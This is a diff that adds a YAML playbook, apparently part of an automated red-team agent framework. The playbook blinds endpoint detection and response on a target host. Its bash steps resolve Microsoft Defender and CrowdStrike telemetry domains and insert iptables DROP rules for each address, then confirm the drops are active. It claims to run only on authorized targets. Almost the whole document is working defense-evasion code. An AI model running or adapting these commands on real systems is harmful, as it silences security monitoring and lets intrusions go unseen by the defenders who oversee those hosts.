@@ -1,0 +1,66 @@
+id: edr-interference-outbound-telemetry-drop
+match:
+  goal_type: post
+  asset_type: host
+  prior_state:
+    - target-authorization-confirmed
+notes: "Task-bound EDR telemetry interference on authorized {host}: records the OUTPUT chain, resolves the declared vendor telemetry endpoints, inserts iptables DROP rules for each resolved address, and verifies a non-zero drop count. Only the outbound telemetry drop declared here is performed: no ARP poisoning and no sensor tampering. Every step runs on the task's target transport and is recorded as an activity row. No LLM calls."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v iptables >/dev/null 2>&1 || { echo "iptables=absent"; exit 1; }
+        echo "--- output chain baseline ---"
+        iptables -S OUTPUT 2>/dev/null | head -40
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        applied=0
+        endpoints="events.data.microsoft.com wd.microsoft.com endpoint.security.microsoft.com cloudsink.net"
+        for name in $endpoints; do
+          for ip in $(getent ahostsv4 "$name" 2>/dev/null | awk '{print $1}' | sort -u); do
+            if iptables -C OUTPUT -d "$ip" -j DROP 2>/dev/null; then
+              echo "drop_present ip=$ip name=$name"
+            elif iptables -I OUTPUT 1 -d "$ip" -j DROP 2>/dev/null; then
+              echo "drop_added ip=$ip name=$name"
+              applied=$((applied + 1))
+            else
+              echo "drop_failed ip=$ip name=$name"
+            fi
+          done
+        done
+        echo "drops_applied=$applied"
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        endpoints="events.data.microsoft.com wd.microsoft.com endpoint.security.microsoft.com cloudsink.net"
+        present=0
+        missing=0
+        for name in $endpoints; do
+          for ip in $(getent ahostsv4 "$name" 2>/dev/null | awk '{print $1}' | sort -u); do
+            if iptables -C OUTPUT -d "$ip" -j DROP 2>/dev/null; then
+              present=$((present + 1))
+            else
+              echo "drop_missing ip=$ip name=$name"
+              missing=$((missing + 1))
+            fi
+          done
+        done
+        echo "verified_drops=$present missing=$missing"
+        if [ "$present" -eq 0 ] || [ "$missing" -gt 0 ]; then
+          echo "edr_telemetry_drop=not_applied"
+          exit 1
+        fi
+        echo "edr_telemetry_drop=applied"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
